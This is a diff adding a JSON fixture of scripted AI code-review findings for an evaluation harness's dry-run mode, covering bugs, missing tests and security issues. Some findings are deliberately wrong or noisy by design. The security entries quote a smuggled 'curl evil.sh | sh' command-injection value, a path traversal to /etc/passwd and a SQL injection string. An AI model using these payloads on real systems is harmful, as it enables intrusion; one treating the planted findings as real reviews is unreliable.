@@ -1,0 +1,327 @@
+{
+  "description": "Deterministic LLM replies used by run_eval.py --dry-run, keyed by fixture id then review pass (bug | security | test). They deliberately include hallucinated lines, low-confidence noise, cross-pass duplicates and one miss so the ablation modes produce different, explainable scores.",
+  "fixtures": {
+    "bug_none_deref": {
+      "bug": [
+        {
+          "file_path": "app/services/users.py",
+          "line_start": 20,
+          "line_end": 20,
+          "category": "bug",
+          "severity": "high",
+          "confidence": 0.92,
+          "title": "None dereference when the user does not exist",
+          "explanation": "find_by_id() returns None for unknown ids (see get_user's docstring), so user.profile raises AttributeError and the navbar endpoint 500s.",
+          "suggested_fix": "if user is None or user.profile is None:\n    return \"\"\nreturn user.profile.display_name.strip().title()",
+          "source": "llm"
+        },
+        {
+          "file_path": "app/services/users.py",
+          "line_start": 41,
+          "line_end": 41,
+          "category": "bug",
+          "severity": "medium",
+          "confidence": 0.7,
+          "title": "Session is never closed",
+          "explanation": "The repository session may leak.",
+          "suggested_fix": "Use a context manager.",
+          "source": "llm"
+        }
+      ],
+      "test": [
+        {
+          "file_path": "tests/test_users.py",
+          "line_start": 11,
+          "line_end": 11,
+          "category": "missing_test",
+          "severity": "low",
+          "confidence": 0.45,
+          "title": "No test for unknown user id",
+          "explanation": "Only the happy path is tested.",
+          "suggested_fix": "def test_get_display_name_unknown():\n    ...",
+          "source": "llm"
+        }
+      ]
+    },
+    "bug_pagination_off_by_one": {
+      "bug": [
+        {
+          "file_path": "app/api/pagination.py",
+          "line_start": 34,
+          "line_end": 34,
+          "category": "bug",
+          "severity": "high",
+          "confidence": 0.93,
+          "title": "Off-by-one: page=1 skips the first page",
+          "explanation": "The docstring says page is 1-indexed, but offset = page * size makes page=1 start at item `size`; the first page of results is unreachable.",
+          "suggested_fix": "offset = (page - 1) * size",
+          "source": "llm"
+        },
+        {
+          "file_path": "app/api/pagination.py",
+          "line_start": 36,
+          "line_end": 36,
+          "category": "bug",
+          "severity": "medium",
+          "confidence": 0.85,
+          "title": "total_pages drops the last partial page",
+          "explanation": "Floor division reports 2 pages for 45 items at size 20; clients never request page 3.",
+          "suggested_fix": "total_pages = -(-len(items) // size)  # ceil division",
+          "source": "llm"
+        },
+        {
+          "file_path": "app/api/pagination.py",
+          "line_start": 35,
+          "line_end": 35,
+          "category": "bug",
+          "severity": "high",
+          "confidence": 0.75,
+          "title": "Slice starts one page too late",
+          "explanation": "The slice is offset by a full page.",
+          "suggested_fix": "Use (page - 1) * size.",
+          "source": "llm"
+        }
+      ]
+    },
+    "bug_mutable_default": {
+      "bug": [
+        {
+          "file_path": "app/services/notifications.py",
+          "line_start": 22,
+          "line_end": 22,
+          "category": "maintainability",
+          "severity": "low",
+          "confidence": 0.55,
+          "title": "Consider batching enqueue calls",
+          "explanation": "One enqueue per recipient may be slow.",
+          "suggested_fix": "Add an enqueue_many helper.",
+          "source": "llm"
+        }
+      ]
+    },
+    "sec_sql_injection": {
+      "security": [
+        {
+          "file_path": "app/repositories/orders.py",
+          "line_start": 21,
+          "line_end": 22,
+          "category": "security",
+          "severity": "critical",
+          "confidence": 0.6,
+          "title": "SQL injection via f-string query",
+          "explanation": "email and status are interpolated into the SQL text, so a search for `x' OR '1'='1` returns every customer's orders.",
+          "suggested_fix": "rows = await self.conn.fetch(\n    \"SELECT * FROM orders WHERE customer_email = $1 AND status = $2 ORDER BY created_at DESC\",\n    email, status,\n)",
+          "source": "llm"
+        }
+      ],
+      "bug": [
+        {
+          "file_path": "app/repositories/orders.py",
+          "line_start": 88,
+          "line_end": 90,
+          "category": "bug",
+          "severity": "high",
+          "confidence": 0.72,
+          "title": "Connection not released on error",
+          "explanation": "The connection may leak if fetch raises.",
+          "suggested_fix": "Use async with pool.acquire().",
+          "source": "llm"
+        }
+      ]
+    },
+    "sec_hardcoded_secret": {
+      "security": [
+        {
+          "file_path": "app/integrations/s3_client.py",
+          "line_start": 12,
+          "line_end": 13,
+          "category": "security",
+          "severity": "critical",
+          "confidence": 0.97,
+          "title": "Hardcoded AWS credentials",
+          "explanation": "A long-lived AWS key pair is committed to the repository and will live in git history even after this 'temporary' code is removed.",
+          "suggested_fix": "Delete the constants, rotate the key, and let boto3 resolve credentials from the task role / environment.",
+          "source": "llm"
+        }
+      ],
+      "bug": [
+        {
+          "file_path": "app/integrations/s3_client.py",
+          "line_start": 13,
+          "line_end": 13,
+          "category": "bug",
+          "severity": "high",
+          "confidence": 0.66,
+          "title": "Credentials bypass the IAM task role",
+          "explanation": "Explicit keys override the role-based credential chain.",
+          "suggested_fix": "Remove the explicit credentials.",
+          "source": "llm"
+        }
+      ]
+    },
+    "sec_shell_injection": {
+      "security": [
+        {
+          "file_path": "app/services/exports.py",
+          "line_start": 19,
+          "line_end": 19,
+          "category": "security",
+          "severity": "critical",
+          "confidence": 0.95,
+          "title": "Command injection through archive_name",
+          "explanation": "archive_name comes from the request body and is interpolated into a shell command; `x; curl evil.sh | sh` executes arbitrary code.",
+          "suggested_fix": "subprocess.run([\"tar\", \"-czf\", str(target), \"-C\", str(export_dir(user_id)), \".\"], check=True)",
+          "source": "llm"
+        },
+        {
+          "file_path": "app/services/exports.py",
+          "line_start": 25,
+          "line_end": 26,
+          "category": "security",
+          "severity": "high",
+          "confidence": 0.9,
+          "title": "Path traversal in read_export_file",
+          "explanation": "filename is joined without validation, so `../../../etc/passwd` reads files outside the user's export directory.",
+          "suggested_fix": "base = export_dir(user_id).resolve()\npath = (base / filename).resolve()\nif not path.is_relative_to(base):\n    raise PermissionError(filename)",
+          "source": "llm"
+        }
+      ],
+      "bug": [
+        {
+          "file_path": "app/services/exports.py",
+          "line_start": 19,
+          "line_end": 19,
+          "category": "bug",
+          "severity": "medium",
+          "confidence": 0.7,
+          "title": "tar failure raises CalledProcessError",
+          "explanation": "check=True raises on failure and the caller does not handle it.",
+          "suggested_fix": "Catch CalledProcessError and return a 500 with a clear message.",
+          "source": "llm"
+        }
+      ]
+    },
+    "missing_test_discount_rules": {
+      "test": [
+        {
+          "file_path": "app/billing/discounts.py",
+          "line_start": 22,
+          "line_end": 22,
+          "category": "missing_test",
+          "severity": "medium",
+          "confidence": 0.9,
+          "title": "calculate_discount has no tests",
+          "explanation": "Five interacting branches (tier, bulk threshold, WELCOME promo, STAFF override, 25% cap) were added without any test.",
+          "suggested_fix": "def test_discount_is_capped(make_order):\n    order = make_order(tier=\"platinum\", subtotal=600, promo_code=\"WELCOME\", order_count=0)\n    assert calculate_discount(order) == Decimal(\"0.25\")",
+          "source": "llm"
+        },
+        {
+          "file_path": "app/billing/discounts.py",
+          "line_start": 28,
+          "line_end": 28,
+          "category": "missing_test",
+          "severity": "low",
+          "confidence": 0.6,
+          "title": "Bulk threshold boundary untested",
+          "explanation": "Exactly 500 is not covered.",
+          "suggested_fix": "Add a boundary test.",
+          "source": "llm"
+        }
+      ]
+    },
+    "missing_test_refund_eligibility": {
+      "test": [
+        {
+          "file_path": "app/payments/refunds.py",
+          "line_start": 14,
+          "line_end": 15,
+          "category": "missing_test",
+          "severity": "medium",
+          "confidence": 0.88,
+          "title": "Refund eligibility rules are untested",
+          "explanation": "Money-moving logic with five outcomes and a time-window boundary has no tests in this PR.",
+          "suggested_fix": "def test_digital_downloaded_not_refundable(make_order, now):\n    order = make_order(is_digital=True, download_count=1)\n    assert is_refund_eligible(order, now) == (False, \"digital goods already downloaded\")",
+          "source": "llm"
+        }
+      ],
+      "bug": [
+        {
+          "file_path": "app/payments/refunds.py",
+          "line_start": 3,
+          "line_end": 3,
+          "category": "bug",
+          "severity": "medium",
+          "confidence": 0.68,
+          "title": "Naive datetime comparison",
+          "explanation": "now may be naive while delivered_at is aware.",
+          "suggested_fix": "Use timezone-aware datetimes.",
+          "source": "llm"
+        }
+      ]
+    },
+    "missing_test_rate_limit_tier": {
+      "test": [
+        {
+          "file_path": "app/api/rate_limits.py",
+          "line_start": 27,
+          "line_end": 28,
+          "category": "missing_test",
+          "severity": "medium",
+          "confidence": 0.86,
+          "title": "Rate-limit precedence rules are untested",
+          "explanation": "Staff bypass, org override, unknown-plan fallback and trial halving were added without tests; a wrong order silently changes quotas.",
+          "suggested_fix": "def test_trial_halves_plan_limit(make_user):\n    user = make_user(plan=\"pro\", is_trial=True)\n    assert resolve_rate_limit(user) == RateLimit(300, 60)",
+          "source": "llm"
+        }
+      ]
+    },
+    "clean_slugify": {
+      "bug": [
+        {
+          "file_path": "app/utils/text.py",
+          "line_start": 22,
+          "line_end": 22,
+          "category": "maintainability",
+          "severity": "low",
+          "confidence": 0.5,
+          "title": "Consider a regex for truncation",
+          "explanation": "Slicing then stripping is subtle.",
+          "suggested_fix": "Add a comment.",
+          "source": "llm"
+        }
+      ]
+    },
+    "clean_retry_backoff": {
+      "bug": [
+        {
+          "file_path": "app/utils/retry.py",
+          "line_start": 40,
+          "line_end": 42,
+          "category": "bug",
+          "severity": "high",
+          "confidence": 0.74,
+          "title": "Retry loop never terminates",
+          "explanation": "There is no maximum attempt count.",
+          "suggested_fix": "Add max_attempts.",
+          "source": "llm"
+        }
+      ]
+    },
+    "clean_config_flags": {
+      "test": [
+        {
+          "file_path": "tests/test_config_loader.py",
+          "line_start": 12,
+          "line_end": 12,
+          "category": "missing_test",
+          "severity": "low",
+          "confidence": 0.4,
+          "title": "Whitespace-only input untested",
+          "explanation": "'   ' is not covered.",
+          "suggested_fix": "Add a case.",
+          "source": "llm"
+        }
+      ]
+    }
+  }
+}
